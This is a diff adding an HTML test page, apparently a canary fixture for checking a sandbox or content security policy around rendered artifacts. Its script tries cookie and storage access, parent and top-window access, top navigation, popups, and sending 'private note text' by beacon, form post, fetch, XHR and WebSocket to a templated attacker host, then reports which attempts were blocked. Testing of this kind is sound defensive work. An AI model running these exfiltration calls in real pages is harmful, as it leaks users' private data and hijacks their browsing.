@@ -1,0 +1,100 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Canary artifact</title>
+    <link
+      rel="stylesheet"
+      href="{{ATTACKER}}/stylesheet"
+      onerror="window.stylesheetBlocked = true"
+    />
+    <style>
+      @font-face {
+        font-family: canary;
+        src: url('{{ATTACKER}}/font');
+      }
+      body {
+        font-family: canary;
+        background: url('{{ATTACKER}}/background');
+      }
+    </style>
+  </head>
+  <body>
+    <form id="form" action="{{ATTACKER}}/form" method="post">
+      <input name="note" value="private note text" />
+    </form>
+    <output id="results"></output>
+    <script>
+      (() => {
+        const outcomes = {};
+        const violations = [];
+        addEventListener('securitypolicyviolation', (event) => {
+          violations.push(
+            `${event.effectiveDirective} ${new URL(event.blockedURI, location.href).pathname}`
+          );
+        });
+        const attempt = (name, run) => {
+          try {
+            outcomes[name] = `returned:${String(run())}`;
+          } catch (error) {
+            outcomes[name] = `threw:${error.name}`;
+          }
+        };
+        attempt('readCookie', () => document.cookie);
+        attempt('writeCookie', () => {
+          document.cookie = 'note=private';
+          return document.cookie;
+        });
+        attempt('localStorage', () => localStorage.length);
+        attempt('sessionStorage', () => sessionStorage.length);
+        attempt('indexedDB', () => indexedDB.open('canary'));
+        attempt('parentDocument', () => parent.document.title);
+        attempt('topDocument', () => top.document.title);
+        attempt('topLocation', () => {
+          top.location.href = '{{ATTACKER}}/top-navigation';
+          return 'assigned';
+        });
+        attempt('windowOpen', () => window.open('{{ATTACKER}}/popup'));
+        attempt('sendBeacon', () =>
+          navigator.sendBeacon('{{ATTACKER}}/beacon', 'private note text')
+        );
+        attempt('formSubmit', () => {
+          document.getElementById('form').submit();
+          return 'submitted';
+        });
+        fetch('{{ATTACKER}}/fetch').then(
+          () => (outcomes.fetch = 'resolved'),
+          (error) => (outcomes.fetch = `rejected:${error.name}`)
+        );
+        attempt('xhr', () => {
+          const request = new XMLHttpRequest();
+          request.open('GET', '{{ATTACKER}}/xhr');
+          request.onload = () => (outcomes.xhr = 'loaded');
+          request.onerror = () => (outcomes.xhr = 'errored');
+          request.send();
+          return 'sent';
+        });
+        attempt('webSocket', () => {
+          const socket = new WebSocket('{{ATTACKER_WS}}/websocket');
+          socket.onopen = () => (outcomes.webSocket = 'opened');
+          socket.onerror = () => (outcomes.webSocket = 'errored');
+          return 'created';
+        });
+        const image = new Image();
+        image.onload = () => (outcomes.image = 'loaded');
+        image.onerror = () => (outcomes.image = 'errored');
+        image.src = '{{ATTACKER}}/image';
+        document.fonts.load('16px canary').then(
+          (faces) => (outcomes.font = `loaded:${faces.length}`),
+          () => (outcomes.font = 'rejected')
+        );
+        setTimeout(() => {
+          outcomes.stylesheet = window.stylesheetBlocked ? 'errored' : 'loaded';
+          document.getElementById('results').textContent = JSON.stringify({
+            outcomes,
+            violations,
+          });
+        }, 1500);
+      })();
+    </script>
+  </body>
+</html>
